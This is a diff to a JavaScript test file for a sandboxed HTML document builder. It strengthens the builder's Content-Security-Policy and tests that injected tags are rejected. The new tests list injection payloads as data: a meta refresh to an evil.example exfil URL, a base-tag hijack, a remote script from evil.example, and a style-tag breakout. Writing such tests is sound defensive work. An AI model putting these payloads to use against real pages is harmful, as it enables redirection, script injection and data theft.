@@ -27,8 +27,12 @@ import {
 {
 	assert.equal(
 		MAKE_REAL_DEFAULT_CSP,
-		"default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data: blob:;",
+		"default-src 'none'; base-uri 'none'; form-action 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data: blob:;",
 	)
+	assert.ok(MAKE_REAL_DEFAULT_CSP.includes("base-uri 'none';"), 'default CSP includes base-uri none')
+	assert.ok(MAKE_REAL_DEFAULT_CSP.includes("form-action 'none';"), 'default CSP includes form-action none')
+	assert.ok(MAKE_REAL_NETWORK_CSP.includes("base-uri 'none';"), 'network CSP includes base-uri none')
+	assert.ok(MAKE_REAL_NETWORK_CSP.includes("form-action 'none';"), 'network CSP includes form-action none')
 
 	const doc = buildSandboxedSrcDoc('<button id="go">Click me</button>', {
 		css: 'button { color: royalblue; }',
@@ -39,9 +43,9 @@ import {
 	assert.match(doc, /^<!DOCTYPE html>/, 'starts with DOCTYPE')
 	assert.ok(
 		doc.includes(
-			'<meta http-equiv="Content-Security-Policy" content="default-src &#39;none&#39;; style-src &#39;unsafe-inline&#39;; script-src &#39;unsafe-inline&#39;; img-src data: blob:;" />',
+			'<meta http-equiv="Content-Security-Policy" content="default-src &#39;none&#39;; base-uri &#39;none&#39;; form-action &#39;none&#39;; style-src &#39;unsafe-inline&#39;; script-src &#39;unsafe-inline&#39;; img-src data: blob:;" />',
 		),
-		'injects strict default CSP meta tag blocking external network/exfil',
+		'injects strict default CSP meta tag blocking external network/exfil, base-uri, and form-action',
 	)
 	assert.ok(doc.includes('<title>Pricing Card</title>'), 'sets document title')
 	assert.ok(doc.includes('<style>\nbutton { color: royalblue; }\n</style>'), 'injects css inside <style>')
@@ -75,6 +79,44 @@ import {
 		/disallowed <\/script> breakout/i,
 		'expected html </script> breakout to be rejected',
 	)
+
+	// Disallowed <meta>, <base>, and <script> tags inside html
+	for (const payload of [
+		'<meta http-equiv="refresh" content="0;url=https://evil.example/exfil">',
+		'<META charset="utf-8">',
+		'<meta/>',
+	]) {
+		assert.throws(
+			() => buildSandboxedSrcDoc(payload),
+			/disallowed <meta> tag/i,
+			`expected html <meta> tag to be rejected: ${payload}`,
+		)
+	}
+	for (const payload of [
+		'<base href="https://evil.example/">',
+		'<BASE target="_top">',
+		'<base/>',
+	]) {
+		assert.throws(
+			() => buildSandboxedSrcDoc(payload),
+			/disallowed <base> tag/i,
+			`expected html <base> tag to be rejected: ${payload}`,
+		)
+	}
+	for (const payload of [
+		'<div><script>alert(1)',
+		'<SCRIPT src="https://evil.example/x.js">',
+		'<script/src=x>',
+	]) {
+		assert.throws(
+			() => buildSandboxedSrcDoc(payload),
+			/disallowed <script> tag/i,
+			`expected html <script> tag to be rejected: ${payload}`,
+		)
+	}
+	// Similar tag prefixes must not be falsely rejected
+	const benignDoc = buildSandboxedSrcDoc('<metadata>ok</metadata><baseline>ok</baseline><scripture>ok</scripture>')
+	assert.ok(benignDoc.includes('<metadata>ok</metadata>'), 'allows benign tag names sharing a prefix')
 
 	assert.throws(
 		() => buildSandboxedSrcDoc('<div>ok</div>', { css: 'body {} </STYLE><script>evil()</script>' }),
